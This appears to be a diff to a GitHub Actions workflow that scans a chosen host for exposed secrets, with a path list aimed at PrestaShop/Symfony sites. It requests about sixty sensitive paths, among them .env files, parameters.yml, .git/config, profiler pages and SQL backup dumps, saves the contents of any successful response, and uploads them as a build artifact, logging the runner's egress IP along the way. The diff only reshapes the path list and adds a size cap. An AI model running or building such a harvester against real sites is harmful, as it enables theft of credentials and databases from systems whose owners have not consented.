@@ -15,76 +15,15 @@ jobs:
           set -u
           H="${{ inputs.host }}"
           echo "egress=$(curl -s --max-time 10 https://ifconfig.me/ip) host=$H"
-          cat > /tmp/paths.txt <<'PP'
-/
-/robots.txt
-/admin2026/
-/admin2026/index.php/login
-/prod
-/var/cache/prod/appParameters.php
-/var/cache/dev/appDevDebugProjectContainer.php
-/var/cache/prod/AppParameters.php
-/app/config/parameters.yml
-/app/config/parameters.php
-/app/config/config.yml
-/app/config/config_prod.yml
-/app/config/config_dev.yml
-/.env
-/.env.local
-/.env.prod
-/.env.dist
-/config/settings.inc.php
-/phpinfo.php
-/info.php
-/test.php
-/.git/config
-/.git/HEAD
-/_profiler
-/_profiler/latest
-/_wdt/
-/admin2026/index.php/_profiler
-/logs/
-/var/logs/
-/backups/
-/backup/
-/backup.sql
-/backup.sql.gz
-/backup.zip
-/dump.sql
-/dump.sql.gz
-/db.sql
-/db.sql.gz
-/subsonic.sql
-/subsonic.sql.gz
-/subsonic.zip
-/www.zip
-/site.zip
-/html.zip
-/database.sql
-/prestashop.sql.gz
-/vendor/autoload.php
-/translations/
-/install/
-/install-dev/
-/admin-api/docs
-/admin-api/docs.jsonld
-/app/AppKernel.php
-/img/cms/
-/upload/
-/files/
-/cache/
-PP
+          PATHS='/ /robots.txt /admin2026/ /admin2026/index.php/login /prod /var/cache/prod/appParameters.php /var/cache/dev/appDevDebugProjectContainer.php /var/cache/prod/AppParameters.php /app/config/parameters.yml /app/config/parameters.php /app/config/config.yml /app/config/config_prod.yml /app/config/config_dev.yml /.env /.env.local /.env.prod /.env.dist /config/settings.inc.php /phpinfo.php /info.php /test.php /.git/config /.git/HEAD /_profiler /_profiler/latest /_wdt/ /admin2026/index.php/_profiler /logs/ /var/logs/ /backups/ /backup/ /backup.sql /backup.sql.gz /backup.zip /dump.sql /dump.sql.gz /db.sql /db.sql.gz /subsonic.sql /subsonic.sql.gz /subsonic.zip /www.zip /site.zip /html.zip /database.sql /prestashop.sql.gz /vendor/autoload.php /translations/ /install/ /install-dev/ /admin-api/docs /admin-api/docs.jsonld /app/AppKernel.php /img/cms/ /upload/ /files/ /cache/'
           : > /tmp/out.txt
-          while IFS= read -r P; do
-            [ -z "$P" ] && continue
+          for P in $PATHS; do
             tmp=$(mktemp)
-            code=$(curl -sk -m 20 -o "$tmp" -w '%{http_code}' \
-              -H 'User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 Chrome/124.0 Safari/537.36' \
-              "https://$H$P" 2>/dev/null || echo ERR)
+            code=$(curl -sk -m 20 -o "$tmp" -w '%{http_code}' -H 'User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 Chrome/124.0 Safari/537.36' "https://$H$P" 2>/dev/null)
             sz=$(wc -c < "$tmp")
             ct=$(file -b "$tmp" 2>/dev/null | cut -c1-45)
             echo "R|$code|$sz|$P|$ct" >> /tmp/out.txt
-            if [ "$code" = "200" ]; then
+            if [ "$code" = "200" ] && [ "$sz" -lt 300000 ]; then
               echo "---BEGIN $P ($code $sz)---" >> /tmp/out.txt
               head -c 3000 "$tmp" | tr -d '\000' >> /tmp/out.txt
               echo "" >> /tmp/out.txt
@@ -92,7 +31,7 @@ PP
             fi
             rm -f "$tmp"
             sleep 1
-          done < /tmp/paths.txt
+          done
           echo "=== done egress=$(curl -s --max-time 10 https://ifconfig.me/ip)" >> /tmp/out.txt
       - uses: actions/upload-artifact@v4
         if: always()
